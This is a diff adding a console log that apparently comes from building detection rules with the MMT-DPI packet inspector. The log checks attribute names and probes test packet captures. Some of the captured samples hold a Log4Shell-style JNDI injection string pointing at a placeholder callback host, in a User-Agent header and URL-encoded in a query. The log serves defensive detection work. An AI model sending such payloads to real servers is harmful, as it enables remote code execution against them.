@@ -1,0 +1,32 @@
+$ dpi_lookup.py check http.method http.uri http.user_agent http.header http.p_payload tcp.p_payload tcp.payload_len
+OK             http.method                              proto_id=153 att_id=1 type=MMT_HEADER_LINE
+OK             http.uri                                 proto_id=153 att_id=4 type=MMT_HEADER_LINE
+OK             http.user_agent                          proto_id=153 att_id=7 type=MMT_HEADER_LINE
+OK             http.header                              proto_id=153 att_id=19 type=MMT_GENERIC_HEADER_LINE
+OK             http.p_payload                           proto_id=153 att_id=4098 type=MMT_DATA_POINTER
+OK             tcp.p_payload                            proto_id=354 att_id=4098 type=MMT_DATA_POINTER
+OK             tcp.payload_len                          proto_id=354 att_id=27 type=MMT_U32_DATA
+--
+7/7 found
+exit=0
+
+$ probe_attrs.sh <lookups-10> http.header
+Error: probe rule did not compile; an attribute is probably unknown to MMT-DPI. Check names with dpi_lookup.py check.
+HALT_SEC: Error 2: Data type for http.header has not implemented yet.
+
+$ probe_attrs.sh <lookups-10> http.method http.uri http.user_agent http.p_payload tcp.p_payload tcp.payload_len
+    10 packets  http.method                         sample=["http.method","GET"]
+    10 packets  http.uri                            sample=["http.uri","/"]
+    10 packets  http.user_agent                     sample=["http.user_agent","${jndi:ldap://callback.invalid/a}"]
+    20 packets  http.p_payload                      sample=["http.p_payload","GET / HTTP/1.1..Host: victim..User-Agent: ${jndi:ldap://callba
+    20 packets  tcp.p_payload                       sample=["tcp.p_payload","GET / HTTP/1.1..Host: victim..User-Agent: ${jndi:ldap://callbac
+   130 packets  tcp.payload_len                     sample=["tcp.payload_len",0]
+
+$ probe_attrs.sh <body-second-segment> http.method tcp.p_payload
+     1 packets  http.method                         sample=["http.method","POST"]
+     3 packets  tcp.p_payload                       sample=["tcp.p_payload","POST /api/login HTTP/1.1..Host: shop.example..User-Agent: Mozil
+
+$ probe_attrs.sh <uri-no-user-agent> http.uri http.user_agent
+     1 packets  http.uri                            sample=["http.uri","/?q=%24%7Bjndi%3Aldap%3A%2F%2Fcallback.invalid%2Fa%7D"]
+     0 packets  http.user_agent                     sample=none
+-- some attributes were never extracted from this pcap (count 0)
